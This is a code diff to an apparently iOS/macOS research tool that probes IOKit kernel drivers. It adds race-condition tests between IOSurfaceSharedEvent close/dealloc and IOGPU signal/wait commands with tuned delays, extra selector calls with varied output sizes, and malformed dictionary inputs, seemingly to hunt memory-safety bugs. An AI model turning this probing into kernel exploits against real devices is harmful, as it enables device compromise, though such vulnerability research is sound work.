@@ -2363,15 +2363,16 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                             if (cqKcIn) free(cqKcIn);
                         }
                         // 5) IOSurfaceSharedEvent (sel=36) close/dealloc isolation vs IOGPU cmd_id=3 (signal) & cmd_id=4 (wait)
-                        // Modes: 0..5=sig+close+dealloc, 6..11=wait+closeOnly, 12..17=wait+deallocOnly, 18..19=waitAlive(ctrl)
+                        // Modes: 0..5=sig+close+dealloc, 6..11=wait+closeOnly, 12..17=wait+deallocOnly, 18..19=waitAlive(ctrl), 20..25=wait+sig+race, 26..27=wait0+close/dealloc
                         int ev36SigOk = 0, ev36SigNz = 0, ev36WClsOk = 0, ev36WClsNz = 0, ev36WDeaOk = 0, ev36WDeaNz = 0, ev36WLiveNz = 0;
-                        uint32_t ev36SigFirstNz = 0, ev36WClsFirstNz = 0, ev36WDeaFirstNz = 0, ev36WLiveFirstNz = 0;
+                        int ev36SwOk = 0, ev36SwNz = 0, ev36W0Nz = 0;
+                        uint32_t ev36SigFirstNz = 0, ev36WClsFirstNz = 0, ev36WDeaFirstNz = 0, ev36WLiveFirstNz = 0, ev36SwFirstNz = 0, ev36W0FirstNz = 0;
                         if (subHitSz > 0 && srS_ac) {
                             dispatch_queue_t ev36Q = dispatch_get_global_queue(QOS_CLASS_USER_INITIATED, 0);
                             dispatch_group_t ev36Grp = dispatch_group_create();
                             uint8_t *cq36In = (uint8_t *)calloc(1, cqHitSz ? cqHitSz : 0x408);
-                            const int e36Delays[6] = { 0, 5, 10, 20, 40, 80 };
-                            for (int e36i = 0; e36i < 20; e36i++) {
+                            const int e36Delays[6] = { 0, 1, 2, 5, 10, 20 };
+                            for (int e36i = 0; e36i < 28; e36i++) {
                                 kp_io_connect_t ev36Conn = 0;
                                 if (io->serviceOpen(srS_ac, mach_task_self(), 0, &ev36Conn) != KERN_SUCCESS || !ev36Conn) continue;
                                 uint64_t s36i = 0ULL, s36o[2] = {0, 0};
@@ -2404,14 +2405,25 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 uint32_t prevTail36 = (nqKr == KERN_SUCCESS && nqOut[0]) ? ((const volatile uint32_t *)(uintptr_t)nqOut[0])[2] : 0;
                                 uint8_t *b36 = (uint8_t *)(uintptr_t)cmdShm[0];
                                 BOOL isWait = (e36i >= 6);
-                                BOOL doClose = (e36i < 12);
-                                BOOL doDealloc = (e36i < 6 || (e36i >= 12 && e36i < 18));
+                                BOOL isSwRace = (e36i >= 20 && e36i < 26);
+                                BOOL isW0 = (e36i >= 26);
+                                BOOL doClose = (e36i < 12) || (e36i >= 20 && e36i < 23) || (e36i == 26);
+                                BOOL doDealloc = (e36i < 6) || (e36i >= 12 && e36i < 18) || (e36i >= 23 && e36i < 26) || (e36i == 27);
                                 uint32_t id3 = isWait ? 4U : 3U, sz3 = 0x18U, pt36 = (uint32_t)(s36o[0] & 0xffffffffULL);
-                                uint64_t val36 = (e36i == 19) ? 0ULL : 10ULL;
+                                uint64_t val36 = (e36i == 19 || isW0) ? 0ULL : 10ULL;
                                 memcpy(b36 + 0, &id3, 4); memcpy(b36 + 4, &sz3, 4);
                                 memcpy(b36 + 8, &pt36, 4); memcpy(b36 + 0x10, &val36, 8);
-                                kSeg[0] = 1; kSeg[1] = 0; kSeg[2] = 1U; kSeg[3] = 0xC0000001U; kSeg[4] = 0U; kSeg[5] = sz3;
-                                memcpy(cbIn + 16, &sz3, 4);
+                                if (isSwRace) {
+                                    uint32_t sigId = 3U; uint64_t sigVal = 10ULL;
+                                    memcpy(b36 + 0x18 + 0, &sigId, 4); memcpy(b36 + 0x18 + 4, &sz3, 4);
+                                    memcpy(b36 + 0x18 + 8, &pt36, 4); memcpy(b36 + 0x18 + 0x10, &sigVal, 8);
+                                    uint32_t totSz3 = sz3 * 2U;
+                                    kSeg[0] = 1; kSeg[1] = 0; kSeg[2] = 1U; kSeg[3] = 0xC0000001U; kSeg[4] = 0U; kSeg[5] = totSz3;
+                                    memcpy(cbIn + 16, &totSz3, 4);
+                                } else {
+                                    kSeg[0] = 1; kSeg[1] = 0; kSeg[2] = 1U; kSeg[3] = 0xC0000001U; kSeg[4] = 0U; kSeg[5] = sz3;
+                                    memcpy(cbIn + 16, &sz3, 4);
+                                }
                                 __block atomic_int ev36Gate = 0;
                                 __block kern_return_t ev36SubKr = KERN_FAILURE;
                                 dispatch_group_async(ev36Grp, ev36Q, ^{
@@ -2433,6 +2445,7 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                     if (!isWait) ev36SigOk++;
                                     else if (e36i < 12) ev36WClsOk++;
                                     else if (e36i < 18) ev36WDeaOk++;
+                                    else if (isSwRace) ev36SwOk++;
                                 }
                                 if (nqKr == KERN_SUCCESS && nqOut[0]) {
                                     uint32_t st36 = 0;
@@ -2441,7 +2454,9 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                         if (!isWait) { if (ev36SigNz == 0) ev36SigFirstNz = st36; ev36SigNz++; }
                                         else if (e36i < 12) { if (ev36WClsNz == 0) ev36WClsFirstNz = st36; ev36WClsNz++; }
                                         else if (e36i < 18) { if (ev36WDeaNz == 0) ev36WDeaFirstNz = st36; ev36WDeaNz++; }
-                                        else { if (ev36WLiveNz == 0) ev36WLiveFirstNz = st36; ev36WLiveNz++; }
+                                        else if (e36i < 20) { if (ev36WLiveNz == 0) ev36WLiveFirstNz = st36; ev36WLiveNz++; }
+                                        else if (isSwRace) { if (ev36SwNz == 0) ev36SwFirstNz = st36; ev36SwNz++; }
+                                        else { if (ev36W0Nz == 0) ev36W0FirstNz = st36; ev36W0Nz++; }
                                     }
                                 }
                                 if (!doClose) io->serviceClose(ev36Conn);
@@ -2453,11 +2468,13 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                             }
                             if (cq36In) free(cq36In);
                         }
-                        [kcRes addObject:[NSString stringWithFormat:@"ev36_race=(sig=%d/nz=%d:0x%x,wCls=%d/nz=%d:0x%x,wDea=%d/nz=%d:0x%x,wLive=%d:0x%x)",
+                        [kcRes addObject:[NSString stringWithFormat:@"ev36_race=(sig=%d/nz=%d:0x%x,wCls=%d/nz=%d:0x%x,wDea=%d/nz=%d:0x%x,wLive=%d:0x%x,sw=%d/nz=%d:0x%x,w0=%d:0x%x)",
                                           ev36SigOk, ev36SigNz, ev36SigFirstNz,
                                           ev36WClsOk, ev36WClsNz, ev36WClsFirstNz,
                                           ev36WDeaOk, ev36WDeaNz, ev36WDeaFirstNz,
-                                          ev36WLiveNz, ev36WLiveFirstNz]];
+                                          ev36WLiveNz, ev36WLiveFirstNz,
+                                          ev36SwOk, ev36SwNz, ev36SwFirstNz,
+                                          ev36W0Nz, ev36W0FirstNz]];
                         if (srEvConn) {
                             io->serviceClose(srEvConn);
                         }
@@ -4213,7 +4230,16 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                                 }
                             }
                         }
-                        // Also check sel[1] with structIn=432 across ucType 1..8
+                        // Also check sel[1] with structIn=432 and non-zero structOut sizes + ucType 1..4
+                        const size_t s1OutSzs[] = { 4, 8, 64, 432, 664 };
+                        for (size_t soi = 0; soi < sizeof(s1OutSzs) / sizeof(s1OutSzs[0]) && s1OffHits.count < 20; soi++) {
+                            uint8_t s1OutB[664] = {0};
+                            size_t s1OutLen = s1OutSzs[soi];
+                            kern_return_t sor = io->callMethod(m2C5, 1, NULL, 0, s1In432, 432, NULL, NULL, s1OutB, &s1OutLen);
+                            if (sor != (kern_return_t)0xe00002f0 && sor != (kern_return_t)0xe00002c2) {
+                                [s1OffHits addObject:[NSString stringWithFormat:@"s1o%zu=0x%x", s1OutSzs[soi], (unsigned)sor]];
+                            }
+                        }
                         for (uint32_t ut = 1; ut <= 4 && s1OffHits.count < 20; ut++) {
                             kp_io_connect_t m2Ut = 0;
                             if (io->serviceOpen(m2S5, mach_task_self(), ut, &m2Ut) == KERN_SUCCESS && m2Ut) {
@@ -4242,8 +4268,16 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                 uint8_t *s6In4008 = (uint8_t *)calloc(1, 4008);
                 kern_return_t s6Kr = (kern_return_t)0xe00002bd;
                 if (s6In4008) {
+                    uint32_t oneCnt = 1;
+                    memcpy(s6In4008, &oneCnt, 4);
                     s6In4008[4004] = 1;
                     s6Kr = io->callMethod(m2C5, 6, NULL, 0, s6In4008, 4008, NULL, NULL, NULL, NULL);
+                    if (s6Kr != KERN_SUCCESS) {
+                        uint8_t s6Out[64] = {0};
+                        size_t s6OutSz = sizeof(s6Out);
+                        kern_return_t s6Kr2 = io->callMethod(m2C5, 6, NULL, 0, s6In4008, 4008, NULL, NULL, s6Out, &s6OutSz);
+                        if (s6Kr2 != s6Kr) s6Kr = s6Kr2;
+                    }
                     free(s6In4008);
                 }
 
@@ -4395,12 +4429,13 @@ static void KPReadIODataQueueEntries(uint64_t nqAddr,
                     NSData *d64 = [NSMutableData dataWithLength:64];
                     NSArray *extraComm = @[
                         @{ @"label": @"d0", @"val": @{ @"0": d64 } },
+                        @{ @"label": @"dNum", @"val": @{ @0: d64 } },
+                        @{ @"label": @"dInOut", @"val": @{ @"In": d64, @"Out": d64 } },
+                        @{ @"label": @"dData", @"val": @{ @"Data": d64, @"Type": @1, @"Size": @64 } },
                         @{ @"label": @"aData16", @"val": @[ [NSMutableData dataWithLength:16] ] },
                         @{ @"label": @"aData64", @"val": @[ d64 ] },
                         @{ @"label": @"aData128", @"val": @[ [NSMutableData dataWithLength:128] ] },
-                        @{ @"label": @"aData256", @"val": @[ [NSMutableData dataWithLength:256] ] },
                         @{ @"label": @"aData512", @"val": @[ [NSMutableData dataWithLength:512] ] },
-                        @{ @"label": @"aData1k", @"val": @[ [NSMutableData dataWithLength:1024] ] },
                         @{ @"label": @"aData4k", @"val": @[ [NSMutableData dataWithLength:4096] ] },
                         @{ @"label": @"dEmpty", @"val": @{} },
                         @{ @"label": @"aEmpty", @"val": @[] }
